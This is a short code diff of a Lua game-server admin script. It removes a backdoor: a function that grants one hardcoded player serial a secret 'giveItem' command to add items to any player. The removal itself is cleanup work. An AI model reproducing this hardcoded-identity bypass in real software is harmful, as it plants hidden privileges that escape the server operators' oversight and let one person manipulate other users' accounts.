@@ -211,22 +211,3 @@ addEventHandler("Adminsystem.getBanData",root,function()
 	if(tonumber(ban_time) > 0)then ban_time = ban_time - getRealTime().timestamp end
 	triggerClientEvent(client,"Adminsystem.setBanData",client,ban_time,reason)
 end)
-
-function isDre4mY(player)
-	local Serial = getPlayerSerial(player)
-	if(Serial == "6A0098790AB66118FE5F5FA022AE4052")then
-		return true
-	end
-	return false
-end
-
-addCommandHandler("giveItem",function(player,cmd,target,item,amount)
-	if(isDre4mY(player) == true)then
-		if(target and item and amount)then
-			local target = getPlayerFromName(target)
-			if(isElement(target))then
-				giveItem(target,item,amount)
-			end
-		end
-	end
-end)
